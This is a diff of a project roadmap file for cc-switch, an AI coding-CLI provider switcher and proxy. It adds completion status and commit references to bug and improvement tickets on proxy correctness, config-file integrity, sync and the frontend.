+CCS-057,"Fix Codex tool-history conversion: content arrays, orphan outputs, malformed arguments",fix,Proxy correctness,M2,P1,high,L,main+pr1,present,partial,"Orphan tool outputs, truncated arguments, parallel media grouping and big integers handled (B14). Remaining: pre-commit failover for unparsable non-truncated tool arguments (validate_buffered_success); product decision on canonicalizing pretty-printed string outputs.",CCS-004,"fix,p1,m2,proxy,transform,codex",B3-04 B3-11 B3-14 P3-12,"### CCS-057 — Fix Codex tool-history conversion: content arrays, orphan outputs, malformed arguments
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity high · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Orphan tool outputs, truncated arguments, parallel media grouping and big integers handled (B14). Remaining: pre-commit failover for unparsable non-truncated tool arguments (validate_buffered_success); product decision on canonicalizing pretty-printed string outputs.
 
 **Problem.** Codex on a Chat provider (DeepSeek, Kimi, GLM, Qwen, OpenRouter) takes an MCP screenshot. The next request carries the image as a giant JSON string. The model cannot see it, token usage explodes, and large images overflow the context window, so every later turn of the session fails.
 
@@ -2194,11 +2308,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream fixed 
 
 Sources: B3-04 (verified:confirmed), B3-11 (verified:confirmed), B3-14 (verified:confirmed), P3-12 (finder-reported) · previous roadmap: PERF-38, PROV-14, PROV-15
 "
-CCS-058,Fix Gemini shadow replay overwriting turns and send enum tool schemas via parametersJsonSchema,fix,Proxy correctness,M2,P1,high,M,main+pr1,present,CCS-004,"fix,p1,m2,proxy,gemini",B4-02 B4-12,"### CCS-058 — Fix Gemini shadow replay overwriting turns and send enum tool schemas via parametersJsonSchema
+CCS-058,Fix Gemini shadow replay overwriting turns and send enum tool schemas via parametersJsonSchema,fix,Proxy correctness,M2,P1,high,M,main+pr1,present,done,"Done in B15 (2389821ec, b2e66108a).",CCS-004,"fix,p1,m2,proxy,gemini",B4-02 B4-12,"### CCS-058 — Fix Gemini shadow replay overwriting turns and send enum tool schemas via parametersJsonSchema
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B15 (2389821ec, b2e66108a).
 
 **Problem.** (a) Rewind/edit: turns A0, A1, A2 are recorded; the user edits the message that followed A0. The next request has one assistant message, so the window is [S(A2)] and A0 is replaced by A2, a reply to a discarded prompt. (b) Interleaved turns from subagents or side calls in the same session shift the window. Text-only assistant messages then receive another request's output, and tool_use messages whose id fell out of the window receive a different call's functionCall args and thoughtSignature. Either way the model silently reasons over a corrupted history (wrong prior answers or tool calls), and nothing is logged. Secondary: memory is bounded only by count (12,800 turns holding full args), and every request deep-clones a session under a process-wide lock.
 
@@ -2231,11 +2347,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B4-02 (verified:confirmed), B4-12 (verified:confirmed) · previous roadmap: PERF-38, PROV-11, PROV-13, PROV-27, PROV-30
 "
-CCS-059,"Extend proxy e2e to Codex/Gemini, managed auth, timeouts and takeover lifecycle; run in CI",improve,Proxy correctness,M2,P1,medium,XL,pr1-new-code,present,CCS-004,"improve,p1,m2,proxy,testing",P3-15 B1-22 P3-16 B3-17,"### CCS-059 — Extend proxy e2e to Codex/Gemini, managed auth, timeouts and takeover lifecycle; run in CI
+CCS-059,"Extend proxy e2e to Codex/Gemini, managed auth, timeouts and takeover lifecycle; run in CI",improve,Proxy correctness,M2,P1,medium,XL,pr1-new-code,present,partial,"Proxy e2e and stream-quirk golden fixtures added (B17, B19). Remaining: a managed-auth resolver seam in pipeline/auth.rs for Copilot/Codex/xAI scenarios; codex_chat quirk goldens; quirks C5, C6, C10, C11, C13 need definitions.",CCS-004,"improve,p1,m2,proxy,testing",P3-15 B1-22 P3-16 B3-17,"### CCS-059 — Extend proxy e2e to Codex/Gemini, managed auth, timeouts and takeover lifecycle; run in CI
 
 `improve` · **P1** · M2 · track D (Proxy correctness) · severity medium · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Proxy e2e and stream-quirk golden fixtures added (B17, B19). Remaining: a managed-auth resolver seam in pipeline/auth.rs for Copilot/Codex/xAI scenarios; codex_chat quirk goldens; quirks C5, C6, C10, C11, C13 need definitions.
 
 **Problem.** PR1's riskiest new behaviour (timeouts, PROXY-41, cancellation, managed auth) and every integration port in this slice have no end-to-end safety net. The suite that does exist is not actually gating merges.
 
@@ -2274,11 +2392,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P3-15 (spot-checked:confirmed), B1-22 (verified:confirmed), P3-16 (finder-reported), B3-17 (verified:confirmed) · previous roadmap: PRODUCT-45, PROV-20, PROV-27, TEST-02, TEST-15, TEST-19, TEST-29
 "
-CCS-060,"Unify file writes in one fs_util: Windows-safe atomic rename, fsync, symlink preservation",fix,Live config and local-data integrity,M2,P1,medium,L,main+pr1,partial,CCS-004,"fix,p1,m2,filesystem,windows,data-loss",X4-02 X4-17 X4-19 B4-09 B6-18,"### CCS-060 — Unify file writes in one fs_util: Windows-safe atomic rename, fsync, symlink preservation
+CCS-060,"Unify file writes in one fs_util: Windows-safe atomic rename, fsync, symlink preservation",fix,Live config and local-data integrity,M2,P1,medium,L,main+pr1,partial,done,Done in B08 (d40cb5a38).,CCS-004,"fix,p1,m2,filesystem,windows,data-loss",X4-02 X4-17 X4-19 B4-09 B6-18,"### CCS-060 — Unify file writes in one fs_util: Windows-safe atomic rename, fsync, symlink preservation
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B08 (d40cb5a38).
 
 **Problem.** On Windows, a transient file lock during a provider switch can delete ~/.claude/settings.json or ~/.codex/config.toml. Those files also hold user-owned content (MCP servers, hooks, permissions) that cc-switch merges in, and after the failure that content survives only in an oddly named tmp file. On every platform, failed writes leave `*.tmp.<nanos>` files next to user configs, and a crash right after the rename can leave an empty file on filesystems that do not order rename after data.
 
@@ -2318,11 +2438,13 @@ Status: main **present** · PR #1 **partial** · cray partial · upstream partia
 
 Sources: X4-02 (spot-checked:confirmed), X4-17 (finder-reported), X4-19 (finder-reported), B4-09 (verified:confirmed), B6-18 (verified:confirmed) · previous roadmap: DB-10, PRODUCT-67, PROV-09, SEC-34
 "
-CCS-061,Make settings.json tolerant of unknown values and stop overlapping full-object saves reverting fields,fix,Live config and local-data integrity,M2,P1,medium,M,main,not-checked,,"fix,p1,m2,settings,data-loss",X2-04 B6-04 F3-15,"### CCS-061 — Make settings.json tolerant of unknown values and stop overlapping full-object saves reverting fields
+CCS-061,Make settings.json tolerant of unknown values and stop overlapping full-object saves reverting fields,fix,Live config and local-data integrity,M2,P1,medium,M,main,not-checked,done,"Done in B18 (4501aaba0, 98e640aec, 99f11bb17).",,"fix,p1,m2,settings,data-loss",X2-04 B6-04 F3-15,"### CCS-061 — Make settings.json tolerant of unknown values and stop overlapping full-object saves reverting fields
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity medium · effort M · applies to `main`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked
+
+Ticket status (2026-12-16): **done**. Done in B18 (4501aaba0, 98e640aec, 99f11bb17).
 
 **Problem.** (1) The Settings page is open when a proxy failover (or tray switch) sets current_provider_claude=B. provider-switched events do not invalidate ['settings'] and window focus does not change. The user flips any auto-saved toggle, and save_settings writes currentProviderClaude=A back. The effective current provider, used for non-failover routing and shown in the UI, silently reverts to the provider that just failed. (2) If update_settings interleaves with mutate_settings, memory and settings.json end up different, and whichever change lost on disk is gone after restart.
 
@@ -2358,11 +2480,13 @@ Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · ups
 
 Sources: X2-04 (finder-reported), B6-04 (verified:confirmed), F3-15 (verified:partially) · previous roadmap: CMD-41, FE-UI-01
 "
-CCS-062,"Harden Codex journal recovery: locked path only, check current content, cover catalog/auth",fix,Live config and local-data integrity,M2,P1,medium,S,pr1-new-code,present,CCS-004,"fix,p1,m2,codex,live-config",P5-03 P5-04 P5-05,"### CCS-062 — Harden Codex journal recovery: locked path only, check current content, cover catalog/auth
+CCS-062,"Harden Codex journal recovery: locked path only, check current content, cover catalog/auth",fix,Live config and local-data integrity,M2,P1,medium,S,pr1-new-code,present,done,"Done in B18 (4c0a597ef, 98e640aec, 99f11bb17).",CCS-004,"fix,p1,m2,codex,live-config",P5-03 P5-04 P5-05,"### CCS-062 — Harden Codex journal recovery: locked path only, check current content, cover catalog/auth
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity medium · effort S · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B18 (4c0a597ef, 98e640aec, 99f11bb17).
 
 **Problem.** Thread A is switching Codex to provider B: the journal is written, the new auth.json is renamed into place, and the config.toml write is pending. At that moment the UI opens the edit dialog and calls read_live_provider_settings. Thread B finds the journal, restores the old auth.json and config.toml, and deletes the journal. Thread A then writes B's config.toml. The result is old auth.json with the new config.toml, which is exactly the mismatched state CFG-27 set out to prevent. There is no journal left to repair it, and the switch reports success.
 
@@ -2397,11 +2521,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P5-03 (spot-checked:confirmed), P5-04 (finder-reported), P5-05 (finder-reported)
 "
-CCS-063,Stop common-config extraction leaking keys/credentials into shared and synced snippets,fix,Live config and local-data integrity,M2,P1,medium,S,main+pr1,present,CCS-004,"fix,p1,m2,live-config,secrets",B7a-11 B7a-05 B7a-03,"### CCS-063 — Stop common-config extraction leaking keys/credentials into shared and synced snippets
+CCS-063,Stop common-config extraction leaking keys/credentials into shared and synced snippets,fix,Live config and local-data integrity,M2,P1,medium,S,main+pr1,present,done,"Done in B18 (fc563b740, 98e640aec, 99f11bb17).",CCS-004,"fix,p1,m2,live-config,secrets",B7a-11 B7a-05 B7a-03,"### CCS-063 — Stop common-config extraction leaking keys/credentials into shared and synced snippets
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B18 (fc563b740, 98e640aec, 99f11bb17).
 
 **Problem.** A frozen first-launch copy of every OpenCode/OpenClaw credential stays in the DB and in every cloud backup indefinitely. Deleting a provider or rotating a leaked key in CC Switch never removes the old secret from this row. The row has no functional purpose.
 
@@ -2436,11 +2562,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B7a-11 (verified:confirmed), B7a-05 (verified:confirmed), B7a-03 (verified:confirmed) · previous roadmap: PRODUCT-01
 "
-CCS-064,Check ownership before deleting or replacing same-named skill directories,fix,Live config and local-data integrity,M2,P1,high,M,integration,present,,"fix,p1,m2,skills,data-loss",I3-02 B9-02 B9-08,"### CCS-064 — Check ownership before deleting or replacing same-named skill directories
+CCS-064,Check ownership before deleting or replacing same-named skill directories,fix,Live config and local-data integrity,M2,P1,high,M,integration,present,done,Done in B19 (3441ddfff).,,"fix,p1,m2,skills,data-loss",I3-02 B9-02 B9-08,"### CCS-064 — Check ownership before deleting or replacing same-named skill directories
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity high · effort M · applies to `integration`
 
 Status: main **present** · PR #1 **present** · cray fixed · upstream present
+
+Ticket status (2026-12-16): **done**. Done in B19 (3441ddfff).
 
 **Problem.** A user has a hand-written ~/.codex/skills/pdf and installs a managed skill 'pdf' enabled only for Claude. Uninstalling it in cc-switch deletes ~/.codex/skills/pdf, with no backup. Enabling the managed 'pdf' for Codex instead silently replaces the user's directory. Either way, user-authored skills are lost permanently.
 
@@ -2477,11 +2605,13 @@ Status: main **present** · PR #1 **present** · cray fixed · upstream present
 
 Sources: I3-02 (spot-checked:confirmed), B9-02 (verified:confirmed), B9-08 (verified:confirmed) · previous roadmap: FE-UI-58, PRODUCT-53, SVC-38, SVC-45, SVC-49
 "
-CCS-065,Backfill external CLAUDE.md/AGENTS.md edits before editing or disabling a prompt,fix,Live config and local-data integrity,M2,P1,high,S,integration,present,,"fix,p1,m2,prompts,data-loss",I3-01 B9-01,"### CCS-065 — Backfill external CLAUDE.md/AGENTS.md edits before editing or disabling a prompt
+CCS-065,Backfill external CLAUDE.md/AGENTS.md edits before editing or disabling a prompt,fix,Live config and local-data integrity,M2,P1,high,S,integration,present,done,Done in B19 (8914905f2).,,"fix,p1,m2,prompts,data-loss",I3-01 B9-01,"### CCS-065 — Backfill external CLAUDE.md/AGENTS.md edits before editing or disabling a prompt
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity high · effort S · applies to `integration`
 
 Status: main **present** · PR #1 **present** · cray fixed · upstream present
+
+Ticket status (2026-12-16): **done**. Done in B19 (8914905f2).
 
 **Problem.** A user enables prompt P for Claude, so cc-switch writes ~/.claude/CLAUDE.md. Later the user adds notes with Claude Code's # memory or an editor, then switches P off in cc-switch. CLAUDE.md is truncated to empty. The added text is now gone: the DB holds P's old content and no backup file was written. The same happens for AGENTS.md and GEMINI.md. The loss is silent and permanent, and it happens on a routine toggle.
 
@@ -2511,11 +2641,13 @@ Status: main **present** · PR #1 **present** · cray fixed · upstream present
 
 Sources: I3-01 (spot-checked:confirmed), B9-01 (verified:confirmed) · previous roadmap: FE-UI-46, FE-UI-52, SESS-07, SVC-39
 "
-CCS-066,"Make ccs and the GUI coexist: no crash recovery under a headless lock, read-only DB opens",fix,Live config and local-data integrity,M2,P1,high,M,pr1-new-code,present,CCS-004,"fix,p1,m2,cli,concurrency",P6-02 P6-03 P6-06,"### CCS-066 — Make ccs and the GUI coexist: no crash recovery under a headless lock, read-only DB opens
+CCS-066,"Make ccs and the GUI coexist: no crash recovery under a headless lock, read-only DB opens",fix,Live config and local-data integrity,M2,P1,high,M,pr1-new-code,present,done,Done in B11 (7d7c4d654).,CCS-004,"fix,p1,m2,cli,concurrency",P6-02 P6-03 P6-06,"### CCS-066 — Make ccs and the GUI coexist: no crash recovery under a headless lock, read-only DB opens
 
 `fix` · **P1** · M2 · track E (Live config and local-data integrity) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B11 (7d7c4d654).
 
 **Problem.** Example: the user runs `ccs proxy start` (headless, with Claude taken over), then opens the desktop app. The GUI 'recovers' the live files, which points Claude Code back at the provider directly and removes the takeover backups, then fails to bind the port and clears the takeover flags. When the headless proxy later stops, its stop_with_restore_keep_state has no backups to restore. The GUI and headless process each believe they own the live files, and the 20 s retry window means the GUI may silently take the lock later while both keep running. A `ccs switch` issued after the retry window will also succeed while the GUI is open.
 
@@ -2550,11 +2682,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P6-02 (spot-checked:confirmed), P6-03 (finder-reported), P6-06 (finder-reported)
 "
-CCS-067,"Make sync uploads atomic (content-addressed artifacts, manifest CAS) and retry failed auto-uploads",fix,"Sync, backup and usage data",M2,P1,medium,L,main+pr1,present,CCS-004,"fix,p1,m2,sync,data-loss",B10-07 P4-05 B10-12 B10-18 F3-06,"### CCS-067 — Make sync uploads atomic (content-addressed artifacts, manifest CAS) and retry failed auto-uploads
+CCS-067,"Make sync uploads atomic (content-addressed artifacts, manifest CAS) and retry failed auto-uploads",fix,"Sync, backup and usage data",M2,P1,medium,L,main+pr1,present,done,Done in B07 (cfae1cf14).,CCS-004,"fix,p1,m2,sync,data-loss",B10-07 P4-05 B10-12 B10-18 F3-06,"### CCS-067 — Make sync uploads atomic (content-addressed artifacts, manifest CAS) and retry failed auto-uploads
 
 `fix` · **P1** · M2 · track F (Sync, backup and usage data) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B07 (cfae1cf14).
 
 **Problem.** One interrupted upload leaves the remote broken: every download fails with a hash mismatch until some device uploads successfully again. With auto-sync, that only happens after another local edit. Concurrent uploads from two devices can produce the same state without any error.
 
@@ -2594,11 +2728,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B10-07 (verified:confirmed), P4-05 (finder-reported), B10-12 (verified:confirmed), B10-18 (verified:confirmed), F3-06 (verified:partially) · previous roadmap: FE-UI-16, SEC-36, SVC-52
 "
-CCS-068,Preserve device-local tables and takeover state on SQL import and restore,fix,"Sync, backup and usage data",M2,P1,high,M,pr1-new-code,present,CCS-004,"fix,p1,m2,backup,db",P4-02 P4-06,"### CCS-068 — Preserve device-local tables and takeover state on SQL import and restore
+CCS-068,Preserve device-local tables and takeover state on SQL import and restore,fix,"Sync, backup and usage data",M2,P1,high,M,pr1-new-code,present,partial,"SQL import keeps device-local tables, live backups and takeover state; keep/replace usage toggle (default keep) (B21). Remaining: AC4, main-mutex hold time still grows with the local log tables on import/restore/sync import (500k-row benchmark).",CCS-004,"fix,p1,m2,backup,db",P4-02 P4-06,"### CCS-068 — Preserve device-local tables and takeover state on SQL import and restore
 
 `fix` · **P1** · M2 · track F (Sync, backup and usage data) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. SQL import keeps device-local tables, live backups and takeover state; keep/replace usage toggle (default keep) (B21). Remaining: AC4, main-mutex hold time still grows with the local log tables on import/restore/sync import (500k-row benchmark).
 
 **Problem.** Export on device Y while proxy takeover is active, then import the .sql on device X, the usual way to move config between machines. X's database now holds Y's live-config backups and takeover flags. At X's next start, recover_from_crash overwrites X's ~/.claude/settings.json, Codex config.toml/auth.json and Gemini .env with Y's backed-up copies and deletes the rows. X's own live configs are lost and exist in no backup. X also takes on Y's gateway/proxy tokens and profile pointers. If X had takeover active, stopping it later restores Y's files instead of X's.
 
@@ -2628,11 +2764,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: P4-02 (spot-checked:confirmed), P4-06 (finder-reported)
 "
-CCS-069,"Stop usage double counting: pruned-history re-imports, reused ids, partial lines",fix,"Sync, backup and usage data",M2,P1,high,M,main+pr1,present,CCS-004,"fix,p1,m2,usage,data",B5-01 B5-02 X2-07,"### CCS-069 — Stop usage double counting: pruned-history re-imports, reused ids, partial lines
+CCS-069,"Stop usage double counting: pruned-history re-imports, reused ids, partial lines",fix,"Sync, backup and usage data",M2,P1,high,M,main+pr1,present,done,Done in B21 (12e7c30f3).,CCS-004,"fix,p1,m2,usage,data",B5-01 B5-02 X2-07,"### CCS-069 — Stop usage double counting: pruned-history re-imports, reused ids, partial lines
 
 `fix` · **P1** · M2 · track F (Sync, backup and usage data) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B21 (12e7c30f3).
 
 **Problem.** A user resumes a Gemini CLI chat or an OpenCode session that was last active 45 days ago. On the next 60 s tick, every old message in that session is inserted again as a new detail row dated 45 days ago, because its request_id and its proxy twin were pruned. The dashboard immediately counts that day's requests, tokens and cost twice (once in the rollup, once in details). The next daily rollup adds the duplicates into usage_daily_rollups, so the inflation becomes permanent. Claude Code would be affected the same way if a resumed session file repeats earlier assistant entries with their original message ids. Historic totals, trends and provider/model stats are overstated, and the user has no way to notice or repair it.
 
@@ -2669,11 +2807,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B5-01 (verified:confirmed), B5-02 (verified:partially), X2-07 (finder-reported)
 "
-CCS-070,"Serialize optimistic provider switches, route Undo through guards, refresh on backend events",fix,"Frontend correctness, a11y and i18n",M2,P1,medium,M,pr1-new-code,present,CCS-004,"fix,p1,m2,frontend,state",P7-03 P7-04 P7-05 P7-02 P7-08,"### CCS-070 — Serialize optimistic provider switches, route Undo through guards, refresh on backend events
+CCS-070,"Serialize optimistic provider switches, route Undo through guards, refresh on backend events",fix,"Frontend correctness, a11y and i18n",M2,P1,medium,M,pr1-new-code,present,done,"Done in B23 (02c6793ee, e5c51a341, 221755f8a).",CCS-004,"fix,p1,m2,frontend,state",P7-03 P7-04 P7-05 P7-02 P7-08,"### CCS-070 — Serialize optimistic provider switches, route Undo through guards, refresh on backend events
 
 `fix` · **P1** · M2 · track G (Frontend correctness, a11y and i18n) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B23 (02c6793ee, e5c51a341, 221755f8a).
 
 **Problem.** Switch A->B from the list, then within the round-trip pick C in Ctrl+K. Mutation 2 snapshots {current:B}, which is optimistic and never confirmed. If B succeeds and C fails, onError writes {current:B}. That happens to be right. If B fails, rollback writes {current:A} while C is still pending. If C then fails, rollback writes {current:B} although the backend is on A. The list highlights the wrong provider until the next refetch or window focus, and the tray disagrees with the UI.
 
@@ -2713,11 +2853,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P7-03 (spot-checked:confirmed), P7-04 (finder-reported), P7-05 (finder-reported), P7-02 (finder-reported), P7-08 (finder-reported)
 "
-CCS-071,Move the remaining synchronous features/* and sync commands off the UI thread and enforce it in architecture tests,improve,"Platform, performance and developer experience",M2,P1,medium,S,pr1-new-code,not-checked,CCS-004,"improve,p1,m2,performance,ui-freeze",P6-07 X4-21 B10-11,"### CCS-071 — Move the remaining synchronous features/* and sync commands off the UI thread and enforce it in architecture tests
+CCS-071,Move the remaining synchronous features/* and sync commands off the UI thread and enforce it in architecture tests,improve,"Platform, performance and developer experience",M2,P1,medium,S,pr1-new-code,not-checked,done,"Done in B26 (632020459, dfaf6b067).",CCS-004,"improve,p1,m2,performance,ui-freeze",P6-07 X4-21 B10-11,"### CCS-071 — Move the remaining synchronous features/* and sync commands off the UI thread and enforce it in architecture tests
 
 `improve` · **P1** · M2 · track H (Platform, performance and developer experience) · severity medium · effort S · applies to `pr1-new-code`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B26 (632020459, dfaf6b067).
 
 **Problem.** With a large proxy_request_logs table, 'Prune now' rolls up and deletes every detail row on the UI thread. The window and tray freeze for the whole operation, which can take seconds on a DB of hundreds of MB, and macOS may show the beach ball. Custom-tool activation over a slow network home has the same effect. This is a regression of CMD-08/PERF-12, which PR #1 itself fixed for commands/.
 
@@ -2753,11 +2895,13 @@ Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · ups
 
 Sources: P6-07 (finder-reported), X4-21 (finder-reported), B10-11 (verified:confirmed) · previous roadmap: DB-05, DB-35, DB-43, SEC-35
 "
-CCS-072,Commit stop/restore and crash recovery per app; keep takeover intent and notify on failure,fix,Proxy correctness,M2,P2,medium,S,main+pr1,present,CCS-004,"fix,p2,m2,proxy,takeover",B1-07 B1-08 B1-13,"### CCS-072 — Commit stop/restore and crash recovery per app; keep takeover intent and notify on failure
+CCS-072,Commit stop/restore and crash recovery per app; keep takeover intent and notify on failure,fix,Proxy correctness,M2,P2,medium,S,main+pr1,present,done,Done in B12 (88a55e216).,CCS-004,"fix,p2,m2,proxy,takeover",B1-07 B1-08 B1-13,"### CCS-072 — Commit stop/restore and crash recovery per app; keep takeover intent and notify on failure
 
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B12 (88a55e216).
 
 **Problem.** Suppose one CLI's restore fails: Gemini's .env is locked by an editor on Windows, ~/.codex/config.toml is read-only, or a backup JSON fails to parse (L1802). The user's 'turn proxy off' then leaves all four apps marked enabled with backups present. The UI shows a concatenated error, and the next launch takes over again every app the user just turned off.
 
@@ -2793,11 +2937,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B1-07 (verified:confirmed), B1-08 (verified:confirmed), B1-13 (verified:confirmed) · previous roadmap: CMD-18, CMD-46, DB-37, PROXY-48
 "
-CCS-073,"Measure stream first-byte/idle timeouts on upstream bytes, not converter output",fix,Proxy correctness,M2,P2,medium,S,main+pr1,present,CCS-004,"fix,p2,m2,proxy,streaming",B2-11,"### CCS-073 — Measure stream first-byte/idle timeouts on upstream bytes, not converter output
+CCS-073,"Measure stream first-byte/idle timeouts on upstream bytes, not converter output",fix,Proxy correctness,M2,P2,medium,S,main+pr1,present,done,Done in B13 (380fa2fd5).,CCS-004,"fix,p2,m2,proxy,streaming",B2-11,"### CCS-073 — Measure stream first-byte/idle timeouts on upstream bytes, not converter output
 
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B13 (380fa2fd5).
 
 **Problem.** Example: a Claude Code user uses an OpenAI-compatible provider such as OpenRouter, which sends ': OPENROUTER PROCESSING' comments while a slow or queued reasoning model has not produced tokens yet. If that silence lasts longer than streaming_idle_timeout (180 s for Claude), the response is cut off mid-stream with an idle-timeout error, even though bytes were arriving. The partial answer is lost and the turn has to be retried. Passthrough streams for the same provider do not have this problem.
 
@@ -2829,11 +2975,13 @@ cray and upstream have the same structure.
 
 Sources: B2-11 (verified:confirmed) · previous roadmap: PROXY-09
 "
-CCS-074,Map Anthropic server tools and Responses text.format correctly across bridges,fix,Proxy correctness,M2,P2,medium,S,main+pr1,present,CCS-004,"fix,p2,m2,proxy,transform",B3-12 B3-13 B3-10,"### CCS-074 — Map Anthropic server tools and Responses text.format correctly across bridges
+CCS-074,Map Anthropic server tools and Responses text.format correctly across bridges,fix,Proxy correctness,M2,P2,medium,S,main+pr1,present,done,"Done in B15 (b554d3cc3, 469598fda, 7a6fbfd5f). Anthropic text.format part carried forward.",CCS-004,"fix,p2,m2,proxy,transform",B3-12 B3-13 B3-10,"### CCS-074 — Map Anthropic server tools and Responses text.format correctly across bridges
 
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B15 (b554d3cc3, 469598fda, 7a6fbfd5f). Anthropic text.format part carried forward.
 
 **Problem.** Claude Code's WebSearch tool sends a sub-request whose only tool is the web_search server tool. Through an openai_chat or openai_responses provider, the model sees a parameterless web_search function. If it calls it, Claude Code gets a client tool_use block instead of server_tool_use/web_search_tool_result blocks, so the search silently returns nothing. Validators that reject null descriptions fail the request outright.
 
@@ -2868,11 +3016,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream partia
 
 Sources: B3-12 (verified:confirmed), B3-13 (verified:confirmed), B3-10 (verified:confirmed) · previous roadmap: PROV-31
 "
-CCS-075,Count mid-stream failures as failures; ignore stale half-open probe outcomes,fix,Proxy correctness,M2,P2,medium,M,pr1-new-code,present,CCS-004,"fix,p2,m2,proxy,circuit-breaker",P2-09 P3-13 B2-07,"### CCS-075 — Count mid-stream failures as failures; ignore stale half-open probe outcomes
+CCS-075,Count mid-stream failures as failures; ignore stale half-open probe outcomes,fix,Proxy correctness,M2,P2,medium,M,pr1-new-code,present,done,Done in B13 (c72179661).,CCS-004,"fix,p2,m2,proxy,circuit-breaker",P2-09 P3-13 B2-07,"### CCS-075 — Count mid-stream failures as failures; ignore stale half-open probe outcomes
 
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B13 (c72179661).
 
 **Problem.** The dashboard, /metrics (ccswitch_proxy_requests_succeeded_total) and the flight recorder, which exists for debugging failed requests (PROXY-21), show 100% success while users get truncated answers. Least-latency ranks a provider that sends headers quickly and then stalls as the best one.
 
@@ -2908,11 +3058,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: P2-09 (verified:confirmed), P3-13 (finder-reported), B2-07 (verified:partially) · previous roadmap: PRODUCT-13, PROXY-09, PROXY-20, PROXY-21, PROXY-42
 "
-CCS-076,"Fix failover and routing: stale switches, hysteresis, Gemini model rules, failover tail, round-robin, least-latency",fix,Proxy correctness,M2,P2,medium,L,main+pr1,present,CCS-004,"fix,p2,m2,proxy,routing",B1-09 B1-16 P2-10 P2-11 P2-13 P2-14,"### CCS-076 — Fix failover and routing: stale switches, hysteresis, Gemini model rules, failover tail, round-robin, least-latency
+CCS-076,"Fix failover and routing: stale switches, hysteresis, Gemini model rules, failover tail, round-robin, least-latency",fix,Proxy correctness,M2,P2,medium,L,main+pr1,present,done,Done in B16 (7bddffb66).,CCS-004,"fix,p2,m2,proxy,routing",B1-09 B1-16 P2-10 P2-11 P2-13 P2-14,"### CCS-076 — Fix failover and routing: stale switches, hysteresis, Gemini model rules, failover tail, round-robin, least-latency
 
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B16 (7bddffb66).
 
